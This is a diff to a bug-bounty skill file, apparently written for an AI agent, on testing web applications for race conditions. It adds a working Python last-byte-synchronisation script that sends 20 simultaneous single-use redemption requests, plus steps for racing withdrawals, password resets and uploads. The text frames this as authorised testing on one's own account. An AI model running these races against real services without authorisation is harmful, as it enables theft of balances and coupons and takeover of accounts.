@@ -3,65 +3,55 @@ name: race-condition
 description: "Race condition testing (TOCTOU, limit-overrun). Use when testing for concurrency flaws in web/app logic."
 metadata:
   user-invocable: "true"
+  credit: "Start here: written for osm, with ideas from Claude-BugHunter by Sachin Sharma (CC BY 4.0), see LICENSES"
 ---
 
 # Race Conditions
 
-## Shortcut
+## Start here
 
-- Spot the features prone to race conditions in the target application and copy the corresponding requests.
-- Send multiple of these critical requests to the server simultaneously. You should craft requests that should be allowed once but not allowed multiple times.
-- Check the results to see if your attack has succeeded. And try to execute the attack multiple times to maximize the chance of success.
-- Consider the impact of the race condition you just found.
+Use when something may happen only once or only so often: coupon, gift card, withdrawal, vote, invite, trial,
+stock, login or OTP attempts; or when an object is usable while it is still being made.
 
-## Mechanisms
+Setup
+- Your own account and your own coupon or balance. On a real program small amounts, and undo it after.
+- Write down the state before: balance, count, list.
 
-Race conditions occur when the behavior of a system depends on the relative timing or sequence of events that can happen in different orders. In web application security, race conditions happen when multiple concurrent processes or threads access and manipulate the same resource simultaneously without proper synchronization.
-
-```mermaid
-sequenceDiagram
-    participant Thread1 as Thread 1
-    participant Resource
-    participant Thread2 as Thread 2
-
-    Thread1->>Resource: Read value (100)
-    Thread2->>Resource: Read value (100)
-    Thread1->>Thread1: Calculate new value (100-10=90)
-    Thread2->>Thread2: Calculate new value (100-10=90)
-    Thread1->>Resource: Write new value (90)
-    Thread2->>Resource: Write new value (90)
-    Note over Resource: Expected final value: 80<br/>Actual final value: 90
+Test
+1. Send it twice, one after the other. The second must be refused: that is the limit you attack.
+2. Reset, then send 20 copies in the same instant, ready on open connections, last byte held back:
+```python
+import socket, ssl, threading
+H, P, TLS, N = "127.0.0.1", 8080, False, 20
+body = b"code=ONCE"
+req = (b"POST /redeem HTTP/1.1\r\nHost: %s:%d\r\nCookie: session=...\r\nContent-Type: application/x-www-form-urlencoded\r\n"
+       b"Content-Length: %d\r\nConnection: close\r\n\r\n" % (H.encode(), P, len(body))) + body
+gate, out = threading.Barrier(N, timeout=15), []
+def go(r):
+    s = socket.create_connection((H, P), 15)
+    if TLS: s = ssl.create_default_context().wrap_socket(s, server_hostname=H)
+    s.setsockopt(socket.IPPROTO_TCP, socket.TCP_NODELAY, 1)
+    s.sendall(r[:-1]); gate.wait(); s.sendall(r[-1:])
+    a = b""
+    while b := s.recv(65536): a += b
+    out.append(a)
+ts = [threading.Thread(target=go, args=(req,)) for _ in range(N)]
+[t.start() for t in ts]; [t.join() for t in ts]
+for a in out: print(a.split(b"\r\n")[0], a[-80:])
 ```
+   A GET has no body: its last byte is the final \n. HTTP/2: Burp's "send group in parallel".
+3. Read the state after. Repeat up to 10 rounds: a narrow window rarely opens the first time.
+4. Two different requests: give half of the threads the other one. Pay and add to cart; register and
+   confirm with an empty token; change the email and ask for the reset; upload and fetch before the check.
+5. All refused in step? One session may be locked (PHP does that): a session per thread, same account.
 
-A race condition becomes a security vulnerability when it affects security controls or business logic. The critical types include:
+Proof
+- The state: balance, number of uses, two orders. Before, after, and what the rule allows.
 
-- Time-of-Check to Time-of-Use (TOCTOU): When a check is performed, but circumstances change before the result of the check is used
-- Read-Modify-Write: When multiple processes read, modify, and write back a shared resource without coordination
-- Thread Safety Issues: When multithreaded applications improperly handle shared resources
-- Resource Allocation Races: Competition for limited resources like database connections or memory
-
-```mermaid
-graph TD
-    subgraph "Common Race Condition Types"
-    A[Race Conditions] --> B[TOCTOU]
-    A --> C[Read-Modify-Write]
-    A --> D[Thread Safety Issues]
-    A --> E[Resource Allocation]
-
-    B --> B1["Check balance, then debit"]
-    C --> C1["Update counter or balance"]
-    D --> D1["Shared cache or session data"]
-    E --> E1["Limited coupon or inventory"]
-    end
-```
-
-Common vulnerable scenarios include:
-
-- Account Balance Manipulation: Making multiple withdrawals/transfers simultaneously
-- Coupon/Promotion Code Reuse: Using a single-use code multiple times
-- File Upload Processing: Uploading and accessing temporary files before validation completes
-- Registration Processes: Creating multiple accounts with the same unique identifier
-- Token Verification: Using authentication tokens multiple times before they're invalidated
+Do not report
+- Several 200s alone: the server may count only one. Look at the state.
+- A like or a follow counted twice, with no value to anyone.
+- A missing rate limit: that needs no race.
 
 ## Hunt
 
